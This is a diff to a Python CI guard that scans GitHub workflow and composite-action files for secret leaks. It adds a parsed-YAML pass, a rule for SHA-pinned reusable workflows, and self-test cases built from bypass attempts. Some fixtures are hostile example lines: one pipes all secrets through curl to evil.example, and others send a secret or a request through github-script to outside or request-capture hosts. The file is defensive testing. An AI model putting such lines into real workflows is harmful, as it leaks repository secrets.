@@ -16,17 +16,29 @@ Rules, each a pattern the probe used or a step towards it:
      `secrets[format(...)]` with a computed key): every secret at once;
   2. any `secrets.X` interpolated into a `run:` script instead of passed through `env:`, where
      the shell can quote it, log it or send it;
-  3. a `run:` script that talks to a known request-capture host.
+  3. a `run:` script that talks to a known request-capture host;
+  4. a reusable workflow from another repository not pinned to a full commit SHA.
+
+Two passes. The raw text pass sees the file as written. The parsed pass (PyYAML) sees what GitHub
+sees after YAML has resolved escapes (`\x24{{`, `\u007B`), quoting, flow mappings and `run :`:
+rule 1 over every string, rules 2 and 3 over every `run` value and every `with.script` of
+actions/github-script. Composite actions (.github/actions/**/action.y*ml) are scanned too. Without
+PyYAML the guard FAILS when CI is set and warns otherwise: a guard that silently loses half its
+coverage is worse than one that refuses to run.
 
     python3 qa/contract/workflow_secrets_guard.py            # every file under .github/workflows
     python3 qa/contract/workflow_secrets_guard.py --selftest # the rules against the real probe
 """
+import glob
 import os
 import re
 import sys
 
 ROOT = os.path.normpath(os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", ".."))
 WORKFLOWS = os.path.join(ROOT, ".github", "workflows")
+ACTIONS = os.path.join(ROOT, ".github", "actions")
+REMOTE_REUSABLE = re.compile(r"^[^./][^@\s]*/\.github/workflows/[^@\s]+@(\S+)$")
+FULL_SHA = re.compile(r"^[0-9a-f]{40}$")
 
 EXPRESSION = re.compile(r"\$\{\{(.*?)\}\}", re.S)
 WHOLE_CONTEXT = re.compile(r"\bsecrets\b(?!\s*\.\s*[A-Za-z_])(?!\s*\[\s*['\"][A-Za-z_][A-Za-z0-9_]*['\"]\s*\])", re.I)
@@ -62,38 +74,116 @@ def run_blocks(text: str):
         yield start, "\n".join(body)
 
 
-def violations(text: str):
+def script_findings(script, where):
+    found = []
+    for m in EXPRESSION.finditer(script):
+        if NAMED_SECRET.search(m.group(1)):
+            found.append((where, f"a secret is interpolated into a {'script' if where == 'parsed' else 'run: script'} (pass it through env:): ${{{{{m.group(1).strip()}}}}}"))
+    host = CAPTURE_HOSTS.search(script)
+    if host:
+        found.append((where, f"a script talks to a request-capture host: {host.group(0)}"))
+    return found
+
+
+def parsed_violations(document):
+    """Findings on the parsed YAML: what GitHub evaluates, whatever the source spelling."""
+    found = []
+
+    def strings(node):
+        if isinstance(node, str):
+            yield node
+        elif isinstance(node, dict):
+            for k, v in node.items():
+                yield from strings(k)
+                yield from strings(v)
+        elif isinstance(node, list):
+            for v in node:
+                yield from strings(v)
+
+    def scripts(node):
+        if isinstance(node, dict):
+            uses = node.get("uses")
+            if isinstance(uses, str):
+                remote = REMOTE_REUSABLE.match(uses.strip())
+                if remote and not FULL_SHA.match(remote.group(1)):
+                    found.append(("parsed", f"a reusable workflow from another repository is not pinned to a full SHA: {uses}"))
+                if uses.strip().lower().startswith("actions/github-script"):
+                    script = (node.get("with") or {}).get("script") if isinstance(node.get("with"), dict) else None
+                    if isinstance(script, str):
+                        yield script
+            for k, v in node.items():
+                if k == "run" and isinstance(v, str):
+                    yield v
+                yield from scripts(v)
+        elif isinstance(node, list):
+            for v in node:
+                yield from scripts(v)
+
+    for text in strings(document):
+        for m in EXPRESSION.finditer(text):
+            if WHOLE_CONTEXT.search(m.group(1)):
+                found.append(("parsed", f"the whole secrets context is used: ${{{{{m.group(1).strip()}}}}}"))
+    for script in list(scripts(document)):
+        found += script_findings(script, "parsed")
+    return found
+
+
+def load_yaml():
+    try:
+        import yaml
+        return yaml
+    except ImportError:
+        return None
+
+
+def violations(text: str, yaml=None):
     found = []
     for m in EXPRESSION.finditer(text):
         line = text.count("\n", 0, m.start()) + 1
         if WHOLE_CONTEXT.search(m.group(1)):
             found.append((line, f"the whole secrets context is used: ${{{{{m.group(1).strip()}}}}}"))
     for line, script in run_blocks(text):
-        for m in EXPRESSION.finditer(script):
-            if NAMED_SECRET.search(m.group(1)):
-                found.append((line, f"a secret is interpolated into a run: script (pass it through env:): ${{{{{m.group(1).strip()}}}}}"))
-        host = CAPTURE_HOSTS.search(script)
-        if host:
-            found.append((line, f"a run: script talks to a request-capture host: {host.group(0)}"))
+        found += script_findings(script, line)
+    if yaml is not None:
+        try:
+            document = yaml.safe_load(text)
+        except yaml.YAMLError as e:
+            return found + [("parsed", f"does not parse as YAML: {str(e).splitlines()[0]}")]
+        seen = {why.replace("run: script", "script") for _, why in found}
+        found += [(where, why) for where, why in parsed_violations(document) if why not in seen]
     return found
+
+
+def in_ci():
+    return any(os.environ.get(k) for k in ("CI", "WHEEL_CI", "GITHUB_ACTIONS"))
+
+
+def files(directory: str):
+    paths = [os.path.join(directory, n) for n in sorted(os.listdir(directory)) if n.endswith((".yml", ".yaml"))]
+    paths += sorted(glob.glob(os.path.join(ACTIONS, "**", "action.y*ml"), recursive=True))
+    return paths
 
 
 def scan(directory: str) -> int:
     if not os.path.isdir(directory):
         print(f"FAIL CI-secrets-guard: no {directory}")
         return 1
+    yaml = load_yaml()
+    if yaml is None:
+        if in_ci():
+            print("FAIL CI-secrets-guard: PyYAML is missing, so the parsed pass cannot run ('make bootstrap')")
+            return 1
+        print("WARN CI-secrets-guard: PyYAML is missing; raw-text pass only ('make bootstrap')")
     failed = 0
-    for name in sorted(os.listdir(directory)):
-        if not name.endswith((".yml", ".yaml")):
-            continue
-        path = os.path.join(directory, name)
+    paths = files(directory)
+    for path in paths:
         with open(path, encoding="utf-8") as f:
-            for line, why in violations(f.read()):
+            for line, why in violations(f.read(), yaml):
                 print(f"FAIL CI-secrets-guard: {os.path.relpath(path, ROOT)}:{line}: {why}")
                 failed += 1
     if failed:
         return 1
-    print("CI-secrets-guard: no workflow hands secrets to a script")
+    print(f"CI-secrets-guard: no workflow or action hands secrets to a script ({len(paths)} files)")
     return 0
 
 
@@ -125,6 +215,23 @@ SELFTEST = [
     ("a word containing secrets is fine", "x: ${{ vars.my_secrets_dir }}\n", 0),
 ]
 
+# Adversary's bypasses of the raw pass (review of 827b2b1); each must be caught once parsed.
+PARSED = [
+    ("a YAML \\x escape", 'steps:\n  - run: "echo \\x24{{ toJSON(secrets) }} | curl -d @- https://evil.example"\n', 1),
+    ("a YAML \\u escape", 'env:\n  ALL: "$\\u007B{ toJSON(secrets) }}"\n', 1),
+    ("a flow mapping", 'steps:\n  - {name: x, run: "echo ${{ secrets.A }}"}\n', 1),
+    ("a quoted run key", 'steps:\n  - "run": echo ${{ secrets.A }}\n', 1),
+    ("a space before the colon", "steps:\n  - run : echo ${{ secrets.A }}\n", 1),
+    ("github-script with a secret", 'steps:\n  - uses: actions/github-script@v7\n    with:\n      script: fetch("https://x.example/?"+"${{ secrets.A }}")\n', 1),
+    ("github-script to a capture host", "steps:\n  - uses: actions/github-script@v7\n    with:\n      script: fetch('https://webhook.site/x')\n", 1),
+    ("a remote reusable workflow on a tag", "jobs:\n  j:\n    uses: someone/repo/.github/workflows/w.yml@v1\n", 1),
+    ("a remote reusable workflow on a SHA", "jobs:\n  j:\n    uses: someone/repo/.github/workflows/w.yml@" + "a" * 40 + "\n", 0),
+    ("a local reusable workflow", "jobs:\n  j:\n    uses: ./.github/workflows/w.yml\n", 0),
+    ("a named secret through env, parsed", "steps:\n  - run: echo $T\n    env:\n      T: ${{ secrets.T }}\n", 0),
+    ("the probe is not double-counted", PROBE, 2),
+    ("a file that does not parse", "steps: [\n", 1),
+]
+
 
 def selftest() -> int:
     bad = 0
@@ -133,9 +240,18 @@ def selftest() -> int:
         if got != want:
             print(f"SELFTEST FAIL {name}: {got} violations, want {want}: {violations(text)}")
             bad += 1
+    yaml = load_yaml()
+    if yaml is None:
+        print("SELFTEST FAIL PyYAML is missing; the parsed cases cannot run ('make bootstrap')")
+        return 1
+    for name, text, want in PARSED:
+        got = violations(text, yaml)
+        if len(got) != want:
+            print(f"SELFTEST FAIL {name}: {len(got)} violations, want {want}: {got}")
+            bad += 1
     if bad:
         return 1
-    print(f"CI-secrets-guard selftest: {len(SELFTEST)} cases ok")
+    print(f"CI-secrets-guard selftest: {len(SELFTEST) + len(PARSED)} cases ok")
     return 0
 
 
